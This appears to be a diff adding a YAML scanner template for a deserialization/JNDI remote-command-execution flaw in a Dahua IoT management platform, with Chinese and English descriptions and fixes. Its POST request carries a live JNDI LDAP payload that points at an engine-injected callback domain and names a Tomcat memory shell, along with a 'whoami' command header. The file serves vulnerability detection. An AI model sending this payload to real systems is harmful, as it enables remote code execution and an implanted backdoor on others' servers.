@@ -1,0 +1,71 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0981
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: /evo-apigw/evo-brm/1.2.0/user/is-exist
+    Headers: "Authorization: \nContent-Type: application/json;charset=utf-8\nTimeoffset: -28800000\nUser-Client: 1\ncmd: whoami"
+    PostData: '{"loginName":"${jndi:ldap://$oobDomain/Basic/TomcatMemshell3}"}'
+    AdditionalParams: ""
+    Remark: 探测请求：反序列化/JNDI 指向反连地址（$oobDomain 由引擎注入）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: oob
+    ResponseIndex: -1
+    Target: body
+    Condition: gt_baseline
+    Content: ""
+    Logic: ""
+    OobWaitMs: 8000
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 75
+Author: TestSecScan
+CweId: CWE-502
+CvssScore: "9.8"
+Fingerprint: ""
+Tech:
+  - dahua
+Tags:
+  - rce
+  - deserialization
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 大华智能物联综合管理平台 is-exist 命令执行漏洞
+    Description: |-
+      智能物联综合管理平台 is-exist 接口处存在远命令执行漏洞，使得攻击者可以通过构造特定的请求远程执行恶意代码。此漏洞可能导致攻击者获取系统权限、执行任意命令，严重威胁系统的机密性和完整性。
+      反序列化/JNDI 地址指向反连域名（$oobDomain 由引擎注入），反连平台按 token 命中即判定。
+      目标无法出网、JDK 受限或反连平台未配置时漏报（安全侧失败）。
+    Solution: 升级到官方修复版本；对相关接口增加鉴权与参数校验；命中后按漏洞类型处置。
+    AffectedProducts: body="*客户端会小于800*" body="/static/fontshd/font-hd.css"
+  en:
+    Name: Dahua Deserialization (OOB)
+    Description: |-
+      Deserialization/JNDI points at the OOB domain ($oobDomain injected by the engine); a token callback confirms it.
+      Misses without egress, on restricted JDKs, or when the OOB platform is not configured.
+    Solution: Upgrade to the official fixed version; add authentication and parameter validation; remediate by vulnerability type after a hit.
+    AffectedProducts: Dahua
+PocType: yaml
+AddTime: 2026-09-29T00:00:00+08:00
+References: https://www.cnvd.org.cn/
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
